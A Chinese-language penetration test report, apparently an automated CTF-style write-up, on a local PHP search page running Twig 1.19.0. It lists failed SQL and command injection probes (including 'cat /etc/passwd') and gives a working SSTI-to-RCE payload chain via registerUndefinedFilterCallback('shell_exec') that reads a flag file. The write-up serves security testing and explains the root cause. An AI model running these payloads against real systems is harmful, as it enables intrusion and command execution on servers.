@@ -1,0 +1,178 @@
+# PHP文章搜索服务渗透测试报告
+
+## 1. 执行概要
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:8080/ |
+| 测试时间 | 2026-12-03 16:06:00 至 16:18:35 |
+| 任务状态 | 已完成 |
+| Flag值 | `flag{af836647-517f-415a-a0a8-90b9bd2115e7}` |
+| 漏洞类型 | Server-Side Template Injection (SSTI) to Remote Code Execution (RCE) |
+| 严重等级 | 高危 |
+
+本次渗透测试针对目标PHP服务的文章搜索功能进行了系统性安全评估。通过依次验证SQL注入、命令注入、SSTI三类注入漏洞，最终确认并利用了Twig 1.19.0模板注入漏洞实现远程代码执行，成功读取位于容器根目录的flag.txt文件。
+
+## 2. 目标环境信息
+
+| 组件 | 版本 |
+|------|------|
+| Web服务器 | Apache/2.4.54 (Debian) |
+| 语言运行时 | PHP/7.4.33 |
+| 模板引擎 | Twig 1.19.0 |
+| 已加载扩展 | core, escaper, optimizer |
+
+## 3. 攻击面分析
+
+### 3.1 入口点确认
+
+- 路径: `POST /`
+- 参数名: `name`
+- 传输方式: `application/x-www-form-urlencoded`
+- 页面功能: 用户输入被直接嵌入Twig模板渲染，输出格式为 `<strong>{input} is in stock! Come back and test another one.</strong>`
+
+### 3.2 攻击面范围
+
+目标为单页面应用，仅暴露一个接受用户输入的端点（根路径POST表单）。无额外API路径、无JavaScript渲染依赖、无隐藏字段或子路径引用。
+
+## 4. 执行过程与结果
+
+### 4.1 子任务1-1: 爬取结果文件读取
+
+**目标**: 读取simple_crawler输出的结果文件获取页面响应体。
+
+**结果**: 爬取结果文件（278字节）仅包含请求统计元数据，不存储实际HTML响应体内容。需通过HTTP请求直接获取页面内容。
+
+### 4.2 子任务1-2: 搜索入口与参数识别
+
+**目标**: 向根路径发送GET请求，确认搜索入口URL、HTTP方法、参数名称。
+
+**结果**: 成功获取页面HTML（324字节），确认搜索入口为 `POST /`，参数名 `name`，传输方式为表单编码。服务器指纹为Apache/2.4.54 (Debian) + PHP/7.4.33。
+
+### 4.3 子任务1-3: SQL注入漏洞验证
+
+**目标**: 对name参数施加4类SQL注入payload进行差分测试。
+
+**测试矩阵**:
+
+| 测试类型 | Payload | 预期信号 | 实际结果 | 判定 |
+|----------|---------|----------|----------|------|
+| 单引号探测 | `name=test'` | SQL错误回显 | 输入原样回显，无错误 | FAIL |
+| 布尔真 | `name=test' AND 1=1-- -` | 结果集差异 | 与基线无差异 | FAIL |
+| 布尔假 | `name=test' AND 1=2-- -` | 结果集差异 | 与基线无差异 | FAIL |
+| UNION注入 | `name=test' UNION SELECT 1,2,3-- -` | 数字回显 | 输入原样回显 | FAIL |
+| 时间盲注 | `name=test' AND SLEEP(3)-- -` | 响应延迟>3s | server仅9.6ms | FAIL |
+
+**关键发现**: 在SQL注入测试的tool_compose中，额外发送的 `name={{7*7}}` 请求返回 `<strong>49 is in stock!</strong>`，同时响应泄露了Twig版本信息。这直接确认了SSTI漏洞的存在。
+
+**结论**: SQL注入不存在，后端不使用SQL查询处理搜索逻辑。
+
+### 4.4 子任务1-4: 命令注入漏洞验证
+
+**目标**: 对name参数施加4类命令注入payload进行差分测试。
+
+**测试矩阵**:
+
+| 测试类型 | Payload | 预期信号 | 实际结果 | 判定 |
+|----------|---------|----------|----------|------|
+| 分号拼接 | `name=test;id` | uid=信息回显 | `test;id is in stock!` | FAIL |
+| 管道符 | `name=test|whoami` | 用户名回显 | `test|whoami is in stock!` | FAIL |
+| 双与号 | `name=test&&cat /etc/passwd` | passwd内容 | 工具层编码截断，后端仅收到`test` | 不适用 |
+| 子shell | `name=test$(id)` | 命令输出 | `test$(id) is in stock!` | FAIL |
+
+**结论**: 命令注入不存在。后端将输入嵌入Twig模板渲染而非传递至shell执行。
+
+### 4.5 子任务1-4(调整后): Twig SSTI RCE利用
+
+**目标**: 利用已确认的Twig 1.19.0 SSTI漏洞构造RCE链获取flag。
+
+**利用过程**:
+
+**第一步 - 基本渲染确认**:
+```
+POST / HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+name={{7*7}}
+```
+响应: `<strong>49 is in stock!</strong>` -- 确认SSTI存在。
+
+**第二步 - RCE链构造（双引号问题）**:
+
+使用双引号的payload `name={{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("cat /flag")}}` 失败，原因：POST form编码中双引号`"`被HTML实体化为`&quot;`，Twig lexer遇到`&`字符报 `Twig_Error_Syntax: Unexpected character "&"`。
+
+**第三步 - 单引号绕过**:
+
+改用单引号：`name={{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('cat /flag')}}`
+
+响应: `<strong> is in stock!</strong>` -- 模板已执行（输入被消费），但`cat /flag`输出为空（/flag文件不存在）。
+
+**第四步 - 探测flag路径**:
+
+`exec()`在PHP中仅返回命令输出的最后一行。使用 `name={{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('ls /')}}` 返回 `<strong>var is in stock!</strong>`，确认RCE可执行但exec返回值受限。
+
+**第五步 - 切换shell_exec获取完整输出**:
+
+`name={{_self.env.registerUndefinedFilterCallback('shell_exec')}}{{_self.env.getFilter('ls /')}}`
+
+响应完整列出了根目录内容，其中包含 `flag.txt`。
+
+**第六步 - 读取flag**:
+
+```
+POST / HTTP/1.1
+Host: 127.0.0.1:8080
+Content-Type: application/x-www-form-urlencoded
+
+name={{_self.env.registerUndefinedFilterCallback('shell_exec')}}{{_self.env.getFilter('cat /flag.txt')}}
+```
+
+响应:
+```
+<strong>"flag{af836647-517f-415a-a0a8-90b9bd2115e7}"
+ is in stock! Come back and test another one. </strong>
+```
+
+## 5. 漏洞详情
+
+### 5.1 漏洞描述
+
+| 字段 | 内容 |
+|------|------|
+| 漏洞名称 | Twig 1.19.0 SSTI导致远程代码执行 |
+| 目标 | http://127.0.0.1:8080/ |
+| 参数 | name (POST body) |
+| 漏洞类型 | SSTI -> RCE |
+| 严重度 | 高危 |
+| CWE | CWE-1336 (Server-Side Template Injection) |
+
+### 5.2 根因分析
+
+后端将用户提交的`name`参数值直接拼接至Twig模板字符串中进行渲染，未对用户输入实施模板语法过滤或沙箱隔离。Twig 1.19.0版本的`Environment`对象通过`_self.env`可访问，其`registerUndefinedFilterCallback`方法允许注册任意PHP函数作为未定义过滤器的回调，`getFilter`方法则以用户输入为参数调用该回调，形成任意命令执行链。
+
+### 5.3 最终利用Payload
+
+```
+{{_self.env.registerUndefinedFilterCallback('shell_exec')}}{{_self.env.getFilter('cat /flag.txt')}}
+```
+
+### 5.4 证据文件
+
+| 类型 | 路径 |
+|------|------|
+| 最终触发请求 | /home/djx/yakit-projects/temp/http-request-2301285611.txt |
+| 最终触发响应 | /home/djx/yakit-projects/temp/http-response-1541825386.txt |
+| 风险记录 | cybersecurity-risk 已落库（severity: high, type: rce） |
+
+## 6. 已排除的攻击路径
+
+| 攻击向量 | 排除依据 |
+|----------|----------|
+| SQL注入 | 5类payload全部证伪，无错误回显、无结果集差异、无时间延迟 |
+| 命令注入 | 4类shell元字符payload全部证伪，输入经Twig渲染而非shell执行 |
+
+## 7. 结论
+
+目标PHP服务的文章搜索功能存在Twig 1.19.0服务端模板注入漏洞。攻击者通过向`name`参数提交Twig表达式即可触发任意命令执行，无需认证。利用链经过以下关键约束调整：(1) 双引号在POST form编码中被实体化为HTML字符导致Twig lexer报错，需使用单引号；(2) PHP `exec()`仅返回最后一行输出，需使用`shell_exec()`获取完整命令结果。最终通过`registerUndefinedFilterCallback('shell_exec')`+`getFilter('cat /flag.txt')`链读取到flag。
+
+**Flag值**: `flag{af836647-517f-415a-a0a8-90b9bd2115e7}`
